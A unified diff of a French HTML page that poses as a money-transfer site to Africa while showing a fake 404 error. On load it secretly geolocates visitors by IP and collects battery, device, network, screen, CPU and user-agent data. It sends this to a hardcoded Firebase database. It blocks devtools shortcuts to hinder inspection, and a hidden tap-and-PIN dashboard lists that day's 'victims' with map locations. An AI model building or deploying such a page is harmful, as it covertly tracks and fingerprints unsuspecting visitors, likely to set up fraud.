@@ -2,89 +2,309 @@
 <html lang="fr">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>404 - Page introuvable</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="theme-color" content="#ffffff">
+
+    <!-- ===== META "FAUX SITE DE TRANSFERT D'ARGENT" ===== -->
+    <title>Transfert d'argent rapide et sécurisé - Afrique</title>
+    <meta name="description" content="Transférez de l'argent vers l'Afrique en quelques secondes. Rapide, sécurisé, sans frais cachés. Recevez instantanément.">
+    <meta name="keywords" content="transfert argent afrique, envoyer argent, mobile money, transfert rapide, paiement afrique">
+    <meta property="og:title" content="Transfert d'argent rapide vers l'Afrique">
+    <meta property="og:description" content="Envoyez de l'argent en Afrique en quelques secondes. Sécurisé et instantané.">
+    <meta property="og:type" content="website">
+    <meta property="og:image" content="https://images.unsplash.com/photo-1580519542036-c47de6196ba5?w=1200">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="Transfert d'argent rapide vers l'Afrique">
+    <meta name="twitter:description" content="Envoyez de l'argent en Afrique en quelques secondes. Sécurisé et instantané.">
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>💸</text></svg>">
+
     <style>
-        /* Style simple et épuré, inspiré des pages 404 classiques */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
+        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+        html, body { height: 100%; }
+
         body {
-            font-family: Arial, sans-serif;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
             background-color: #ffffff;
-            height: 100vh;
+            color: #333;
             display: flex;
             flex-direction: column;
             align-items: center;
             justify-content: center;
             text-align: center;
-            color: #333;
+            padding: 24px;
             user-select: none;
+            -webkit-user-select: none;
+            -webkit-touch-callout: none;
+            overflow: hidden;
         }
-        .error-icon {
-            width: 100px;
-            height: 100px;
-            border: 4px solid #ccc;
-            border-radius: 50%;
+
+        /* ===== CONTENU 404 ===== */
+        .content {
+            position: relative;
+            z-index: 1;
             display: flex;
+            flex-direction: column;
             align-items: center;
-            justify-content: center;
-            margin-bottom: 20px;
-            background-color: #f9f9f9;
+            animation: fadeUp .7s cubic-bezier(.2,.8,.2,1) both;
         }
-        .error-icon span {
-            font-size: 50px;
-            font-weight: bold;
-            color: #aaa;
-            line-height: 1;
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(14px); }
+            to   { opacity: 1; transform: translateY(0); }
         }
+
+        .error-icon {
+            width: 104px; height: 104px;
+            border: 4px solid #d4d4d4; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            margin-bottom: 24px;
+            background: linear-gradient(160deg, #fafafa, #f0f0f0);
+            box-shadow: 0 16px 40px -22px rgba(0,0,0,.35);
+            animation: pulseIcon 2.4s ease-in-out infinite alternate;
+            cursor: pointer;
+            transition: transform .15s ease, border-color .2s ease;
+        }
+        .error-icon:active { transform: scale(.94); }
+        @keyframes pulseIcon {
+            from { transform: scale(1); }
+            to   { transform: scale(1.04); }
+        }
+        .error-icon span { font-size: 52px; font-weight: 700; color: #b0b0b0; line-height: 1; pointer-events: none; }
+
         h1 {
-            font-size: 24px;
-            font-weight: normal;
-            margin-bottom: 10px;
+            font-size: clamp(20px, 4.5vw, 26px);
+            font-weight: 600;
+            margin-bottom: 12px;
+            letter-spacing: -.2px;
         }
         p {
-            font-size: 16px;
+            font-size: clamp(14px, 3.2vw, 16px);
             color: #777;
             max-width: 500px;
-            margin-bottom: 20px;
+            line-height: 1.55;
+            margin-bottom: 24px;
         }
         .error-code {
-            font-size: 14px;
+            font-size: 13px;
+            letter-spacing: 1.5px;
+            text-transform: uppercase;
             color: #bbb;
+            padding: 7px 16px;
+            border: 1px solid #e5e5e5;
+            border-radius: 999px;
+            background: #fafafa;
+        }
+
+        /* ===== MODALE PIN ===== */
+        #pin-modal {
+            position: fixed; inset: 0; z-index: 2000;
+            display: none; align-items: center; justify-content: center;
+            background: rgba(0,0,0,.75); backdrop-filter: blur(6px);
+        }
+        #pin-modal.visible { display: flex; }
+        .pin-box {
+            background: #111827; border: 1px solid #1f2937; border-radius: 18px;
+            padding: 28px 24px; width: min(340px, 90vw); text-align: center;
+            box-shadow: 0 30px 80px -30px rgba(0,0,0,1);
+            animation: fadeUp .35s cubic-bezier(.2,.8,.2,1) both;
+        }
+        .pin-box h3 { font-size: 18px; margin-bottom: 6px; color: #fff; }
+        .pin-box p  { font-size: 13px; color: #94a3b8; margin-bottom: 18px; }
+        #pin-input {
+            width: 100%; padding: 14px; font-size: 24px; text-align: center;
+            letter-spacing: 8px; font-weight: 700;
+            background: #0b1220; border: 1px solid #334155; border-radius: 10px;
+            color: #fff; outline: none;
+        }
+        #pin-input:focus { border-color: #3b82f6; }
+        #pin-error { color: #ef4444; font-size: 13px; margin-top: 10px; min-height: 18px; }
+        .pin-actions { display: flex; gap: 10px; margin-top: 18px; }
+        .pin-actions button {
+            flex: 1; padding: 12px; font-family: inherit; font-size: 14px;
+            font-weight: 700; border: none; border-radius: 10px; cursor: pointer;
+        }
+        #pin-cancel { background: #1f2937; color: #cbd5e1; }
+        #pin-submit { background: linear-gradient(135deg, #3b82f6, #a855f7); color: #fff; }
+
+        /* ===== DASHBOARD ===== */
+        #dashboard {
+            position: fixed; inset: 0; z-index: 1500;
+            display: none; flex-direction: column;
+            background: #0a0a0a; color: #fff;
+            overflow: hidden;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+        }
+        #dashboard.visible { display: flex; }
+
+        .dash-header {
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 14px 18px; border-bottom: 1px solid #27272a;
+            background: #18181b;
+            flex-wrap: wrap; gap: 8px;
+        }
+        .dash-header h2 {
+            font-size: 15px; letter-spacing: .5px;
+            color: #ef4444; text-transform: uppercase; font-weight: 900;
+        }
+        .dash-actions { display: flex; gap: 8px; align-items: center; flex-wrap: wrap; }
+        .dash-actions .count {
+            font-size: 12px; color: #a1a1aa; background: #27272a;
+            padding: 4px 10px; border-radius: 999px; white-space: nowrap;
+        }
+        .dash-actions button {
+            padding: 7px 12px; font-family: inherit; font-size: 12px;
+            font-weight: 700; border: 1px solid #3f3f46; border-radius: 8px;
+            background: #27272a; color: #d4d4d8; cursor: pointer;
+        }
+        .dash-actions button:hover { border-color: #52525b; color: #fff; }
+        #dash-close { background: #ef4444; border-color: #ef4444; color: #fff; }
+
+        .dash-list {
+            flex: 1; overflow-y: auto; padding: 16px;
+            display: flex; flex-direction: column; gap: 10px;
+            max-width: 900px; width: 100%; margin: 0 auto;
+        }
+        .dash-empty {
+            text-align: center; color: #71717a; font-size: 14px;
+            padding: 40px 20px; line-height: 1.6;
+        }
+
+        details {
+            border: 1px solid #27272a; border-radius: 10px;
+            background-color: #18181b; overflow: hidden;
+            animation: fadeUp .35s cubic-bezier(.2,.8,.2,1) both;
+        }
+        summary {
+            padding: 12px 14px; cursor: pointer;
+            display: flex; justify-content: space-between; align-items: center;
+            list-style: none; transition: background .2s; gap: 10px;
+        }
+        summary::-webkit-details-marker { display: none; }
+        summary:hover { background-color: #1f1f23; }
+        .summary-left { display: flex; align-items: center; gap: 10px; min-width: 0; }
+        .status-dot {
+            width: 8px; height: 8px; border-radius: 50%;
+            background-color: #ef4444; animation: pulse 1.5s infinite;
+            flex-shrink: 0;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+        .summary-ip {
+            font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+            color: #4ade80; font-weight: 700; font-size: .9rem;
+            overflow: hidden; text-overflow: ellipsis; white-space: nowrap;
+        }
+        .summary-city { color: #a1a1aa; font-size: .82rem; }
+        .summary-meta {
+            display: flex; align-items: center; gap: 10px;
+            color: #71717a; font-size: .72rem; flex-shrink: 0;
+        }
+        .details-content {
+            padding: 14px; background-color: #0f0f10;
+            border-top: 1px solid #27272a;
+        }
+        .info-grid {
+            display: grid; grid-template-columns: 1fr 1fr;
+            gap: 10px 14px; font-size: .82rem;
+        }
+        .info-item { display: flex; flex-direction: column; min-width: 0; }
+        .info-label {
+            font-size: .66rem; color: #71717a;
+            text-transform: uppercase; letter-spacing: .05em;
+        }
+        .info-value {
+            font-weight: 600; color: #e4e4e7;
+            word-break: break-word;
+        }
+        .mono { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; }
+
+        /* ===== TOAST ===== */
+        .toast {
+            position: fixed; left: 50%; bottom: 32px; z-index: 3000;
+            padding: 10px 18px; border-radius: 999px; font-size: 14px;
+            color: #e2e8f0; background: rgba(15,23,42,.92);
+            border: 1px solid rgba(148,163,184,.25); backdrop-filter: blur(8px);
+            opacity: 0; transform: translate(-50%, 20px); pointer-events: none;
+            transition: opacity .3s ease, transform .3s ease;
+        }
+        .toast.show { opacity: 1; transform: translate(-50%, 0); }
+
+        @media (max-width: 640px) {
+            .info-grid { grid-template-columns: 1fr; }
+            .dash-header h2 { font-size: 13px; }
+            .summary-city { display: none; }
+        }
+        @media (prefers-reduced-motion: reduce) {
+            *, *::before, *::after {
+                animation-duration: .01ms !important;
+                animation-iteration-count: 1 !important;
+                transition-duration: .01ms !important;
+            }
         }
     </style>
 </head>
 <body>
-    <div class="error-icon">
-        <span>!</span>
+
+    <!-- ===== CONTENU 404 ===== -->
+    <div class="content">
+        <div class="error-icon" id="error-icon" title="">
+            <span>!</span>
+        </div>
+        <h1>Page introuvable</h1>
+        <p>La page que vous recherchez a peut-être été supprimée, renommée ou est temporairement indisponible.</p>
+        <div class="error-code">Erreur 404</div>
     </div>
-    <h1>Page introuvable</h1>
-    <p>La page que vous recherchez a peut-être été supprimée, renommée ou est temporairement indisponible.</p>
-    <div class="error-code">Erreur 404</div>
+
+    <!-- ===== MODALE PIN ===== -->
+    <div id="pin-modal">
+        <div class="pin-box">
+            <h3>🔐 Accès restreint</h3>
+            <p>Entre le code PIN pour ouvrir le dashboard</p>
+            <input id="pin-input" type="password" inputmode="numeric" maxlength="4" placeholder="••••" autocomplete="off">
+            <div id="pin-error"></div>
+            <div class="pin-actions">
+                <button id="pin-cancel" type="button">Annuler</button>
+                <button id="pin-submit" type="button">Valider</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== DASHBOARD ===== -->
+    <div id="dashboard">
+        <div class="dash-header">
+            <h2>📊 Aujourd'hui</h2>
+            <div class="dash-actions">
+                <span class="count" id="visit-count">0 visiteur</span>
+                <button id="dash-close" type="button">Fermer</button>
+            </div>
+        </div>
+        <div class="dash-list" id="dash-list">
+            <div class="dash-empty">Aucune victime aujourd'hui...</div>
+        </div>
+    </div>
+
+    <!-- ===== TOAST ===== -->
+    <div id="toast" class="toast"></div>
 
     <script type="module">
-        // Anti-inspect : désactiver clic droit et raccourcis clavier courants
-        document.addEventListener('contextmenu', function(e) {
-            e.preventDefault();
-        });
-
-        document.addEventListener('keydown', function(e) {
-            // Bloquer F12, Ctrl+U, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+Shift+C
+        /* ========== ANTI-INSPECT ========== */
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('dragstart', e => e.preventDefault());
+        document.addEventListener('keydown', e => {
             if (
                 e.key === 'F12' ||
                 (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) ||
                 (e.ctrlKey && e.key === 'U')
-            ) {
-                e.preventDefault();
-            }
+            ) e.preventDefault();
         });
 
-        // ========== COLLECTE ET ENVOI FIREBASE ==========
+        /* ========== FIREBASE ========== */
         import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
-        import { getFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
+        import {
+            getFirestore, collection, addDoc, serverTimestamp,
+            onSnapshot, query, orderBy, limit
+        } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
 
         const firebaseConfig = {
             apiKey: "AIzaSyA3LiNjxsV9HTcFd2ghlItTipted9rdQkU",
@@ -99,15 +319,15 @@
         const app = initializeApp(firebaseConfig);
         const db = getFirestore(app);
 
+        /* ========== COLLECTE (page 404) ========== */
         async function collectAndSendData() {
             let geoData = {};
             try {
                 const response = await fetch('https://get.geojs.io/v1/ip/geo.json');
-                geoData = await response.json();
+                if (response.ok) geoData = await response.json();
             } catch (e) {}
 
-            let batteryLevel = "N/A";
-            let chargingStatus = "N/A";
+            let batteryLevel = "N/A", chargingStatus = "N/A";
             if ('getBattery' in navigator) {
                 try {
                     const battery = await navigator.getBattery();
@@ -187,6 +407,189 @@
         }
 
         collectAndSendData();
+
+        /* ========== DASHBOARD + PIN ========== */
+        const PIN_CODE = '2008';
+        const errorIcon = document.getElementById('error-icon');
+        const pinModal  = document.getElementById('pin-modal');
+        const pinInput  = document.getElementById('pin-input');
+        const pinError  = document.getElementById('pin-error');
+        const pinSubmit = document.getElementById('pin-submit');
+        const pinCancel = document.getElementById('pin-cancel');
+        const dashboard = document.getElementById('dashboard');
+        const dashList  = document.getElementById('dash-list');
+        const dashClose = document.getElementById('dash-close');
+        const visitCount= document.getElementById('visit-count');
+        const toastEl   = document.getElementById('toast');
+
+        let unsubscribe = null;
+
+        function showToast(msg) {
+            toastEl.textContent = msg;
+            toastEl.classList.add('show');
+            clearTimeout(showToast._t);
+            showToast._t = setTimeout(() => toastEl.classList.remove('show'), 2200);
+        }
+
+        /* ===== 4 clics rapides sur l'icône ===== */
+        let tapCount = 0, tapTimer = null;
+        errorIcon.addEventListener('click', () => {
+            tapCount++;
+            clearTimeout(tapTimer);
+            if (tapCount >= 4) {
+                tapCount = 0;
+                openPinModal();
+                return;
+            }
+            tapTimer = setTimeout(() => { tapCount = 0; }, 900);
+        });
+
+        function openPinModal() {
+            pinInput.value = '';
+            pinError.textContent = '';
+            pinModal.classList.add('visible');
+            setTimeout(() => pinInput.focus(), 100);
+        }
+        function closePinModal() { pinModal.classList.remove('visible'); }
+
+        /* ===== Filtre "aujourd'hui" ===== */
+        function isToday(ts) {
+            if (!ts) return false;
+            const d = ts.seconds ? new Date(ts.seconds * 1000) : new Date(ts);
+            const now = new Date();
+            return d.getFullYear() === now.getFullYear() &&
+                   d.getMonth()    === now.getMonth()    &&
+                   d.getDate()     === now.getDate();
+        }
+
+        function openDashboard() {
+            dashboard.classList.add('visible');
+            if (unsubscribe) unsubscribe();
+
+            const q = query(
+                collection(db, "visites_mysteres"),
+                orderBy("date_clic", "desc"),
+                limit(100)
+            );
+
+            unsubscribe = onSnapshot(q, (snapshot) => {
+                dashList.innerHTML = '';
+
+                const todayDocs = [];
+                snapshot.forEach(doc => {
+                    const data = doc.data();
+                    if (isToday(data.date_clic)) todayDocs.push(data);
+                });
+
+                visitCount.textContent = todayDocs.length + ' visiteur' + (todayDocs.length > 1 ? 's' : '');
+
+                if (todayDocs.length === 0) {
+                    dashList.innerHTML = '<div class="dash-empty">Aucune victime aujourd\'hui...</div>';
+                    return;
+                }
+
+                todayDocs.forEach(data => {
+                    const details = document.createElement('details');
+
+                    let heure = data.heure_locale || 'à l\'instant';
+                    try {
+                        if (data.date_clic && data.date_clic.seconds) {
+                            heure = new Date(data.date_clic.seconds * 1000)
+                                .toLocaleTimeString('fr-FR', { hour: '2-digit', minute: '2-digit' });
+                        }
+                    } catch (e) {}
+
+                    const summary = document.createElement('summary');
+                    summary.innerHTML = `
+                        <div class="summary-left">
+                            <span class="status-dot"></span>
+                            <span class="summary-ip">${data.ip || 'N/A'}</span>
+                            <span class="summary-city">${data.ville || 'Inconnue'}</span>
+                        </div>
+                        <div class="summary-meta">
+                            <span>${heure}</span>
+                            <span>${data.session_id || ''}</span>
+                        </div>
+                    `;
+
+                    const content = document.createElement('div');
+                    content.className = 'details-content';
+
+                    let mapHtml = '';
+                    if (data.latitude && data.longitude) {
+                        mapHtml = `
+                            <div style="margin-bottom:14px">
+                                <iframe style="width:100%;height:160px;border-radius:8px;border:1px solid #3f3f46"
+                                    src="https://maps.google.com/maps?q=${data.latitude},${data.longitude}&z=12&output=embed"
+                                    loading="lazy"></iframe>
+                            </div>
+                        `;
+                    }
+
+                    const rows = [
+                        ['IP', data.ip], ['Ville', data.ville], ['Pays', data.pays], ['FAI', data.isp],
+                        ['Batterie', data.batterie], ['État batterie', data.etat_batterie],
+                        ['Appareil', data.type_appareil], ['Connexion', data.connexion],
+                        ['Débit', data.debit], ['RTT', data.rtt], ['Langue', data.langue],
+                        ['Fuseau horaire', data.fuseau_horaire], ['Résolution', data.resolution_ecran],
+                        ['Profondeur couleur', data.profondeur_couleur], ['Cookies actifs', data.cookies_actifs],
+                        ['En ligne', data.statut_online], ['Points tactiles', data.points_tactiles],
+                        ['Orientation', data.orientation_ecran], ['Ratio pixel', data.pixel_ratio],
+                        ['Webdriver', data.webdriver], ['CPU', data.cpu_cores], ['RAM', data.ram],
+                        ['URL page', data.url_page], ['User Agent', data.user_agent]
+                    ];
+
+                    content.innerHTML = mapHtml + '<div class="info-grid">' +
+                        rows.map(([k, v]) => `
+                            <div class="info-item">
+                                <span class="info-label">${k}</span>
+                                <span class="info-value ${k === 'IP' || k === 'URL page' || k === 'User Agent' ? 'mono' : ''}">${v || 'N/A'}</span>
+                            </div>
+                        `).join('') +
+                    '</div>';
+
+                    details.appendChild(summary);
+                    details.appendChild(content);
+                    dashList.appendChild(details);
+                });
+            }, (err) => {
+                console.error('Erreur Firestore:', err);
+                dashList.innerHTML = '<div class="dash-empty">Erreur de connexion au dashboard.<br>' + err.message + '</div>';
+            });
+        }
+
+        function closeDashboard() {
+            dashboard.classList.remove('visible');
+            if (unsubscribe) { unsubscribe(); unsubscribe = null; }
+        }
+
+        /* ===== ÉVÉNEMENTS ===== */
+        pinCancel.addEventListener('click', closePinModal);
+        pinModal.addEventListener('click', (e) => { if (e.target === pinModal) closePinModal(); });
+
+        pinSubmit.addEventListener('click', () => {
+            if (pinInput.value === PIN_CODE) {
+                closePinModal();
+                openDashboard();
+            } else {
+                pinError.textContent = 'Code PIN incorrect';
+                pinInput.value = '';
+                pinInput.focus();
+            }
+        });
+
+        pinInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') pinSubmit.click();
+        });
+
+        dashClose.addEventListener('click', closeDashboard);
+
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Escape') {
+                if (dashboard.classList.contains('visible')) closeDashboard();
+                else if (pinModal.classList.contains('visible')) closePinModal();
+            }
+        });
     </script>
 </body>
 </html>
